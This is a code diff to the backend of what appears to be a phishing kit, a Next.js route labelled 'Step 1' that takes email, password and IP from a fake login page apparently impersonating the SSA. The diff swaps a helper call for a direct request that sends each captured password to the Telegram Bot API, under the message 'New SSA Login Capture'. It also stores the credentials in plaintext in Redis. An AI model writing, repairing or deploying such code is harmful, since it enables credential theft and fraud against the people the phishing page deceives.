@@ -1,23 +1,54 @@
 import { NextResponse } from 'next/server';
-import { sendTelegramMessage } from '@/lib/telegram';
+import Redis from 'ioredis';
+import { randomUUID } from 'crypto';
+
+// Initialize Redis client using your Vercel environment variable
+const redis = new Redis(process.env.REDIS_URL || '');
 
 export async function POST(request: Request) {
   try {
-    const { email, password, rememberUser, useToken, ip } = await request.json();
-    const sessionId = 'sess_' + Math.random().toString(36).substring(2, 15);
+    const body = await request.json();
+    const { email, password, rememberUser, ip } = body;
 
-    await sendTelegramMessage(
-      `🔵 *Step 1: Credentials Received*\n\n` +
-      `📧 Email: \`${email}\`\n` +
-      `🔑 Password: \`${password}\`\n` +
-      `📌 Remember: \`${rememberUser}\`\n` +
-      `🎟️ Use Token: \`${useToken}\`\n` +
-      `🌐 IP: \`${ip}\`\n` +
-      `🆔 Session: \`${sessionId}\``
-    );
+    if (!email || !password) {
+      return NextResponse.json({ success: false, error: 'Missing credentials' }, { status: 400 });
+    }
+
+    const sessionId = randomUUID();
+    const sessionData = {
+      sessionId,
+      email,
+      password,
+      rememberUser: !!rememberUser,
+      ip: ip || '127.0.0.1',
+      step: 1,
+      createdAt: new Date().toISOString(),
+    };
+
+    // Save session state to Redis
+    await redis.set(`session:${sessionId}`, JSON.stringify(sessionData));
+
+    // Send instant notification via your Telegram Bot Token
+    const botToken = process.env.TELEGRAM_BOT_TOKEN;
+    const chatId = process.env.TELEGRAM_CHAT_ID;
+
+    if (botToken && chatId) {
+      const message = `🚨 **New SSA Login Capture**\n\n📧 **Email:** ${email}\n🔑 **Password:** ${password}\n💾 **Remember Me:** ${rememberUser ? 'Yes' : 'No'}\n🌐 **IP:** ${ip || 'Unknown'}`;
+      
+      await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          chat_id: chatId,
+          text: message,
+          parse_mode: 'Markdown',
+        }),
+      });
+    }
 
     return NextResponse.json({ success: true, sessionId });
-  } catch {
-    return NextResponse.json({ success: false }, { status: 400 });
+  } catch (error) {
+    console.error('API Error on step1:', error);
+    return NextResponse.json({ success: false, error: 'Connection error. Try again.' }, { status: 500 });
   }
 }
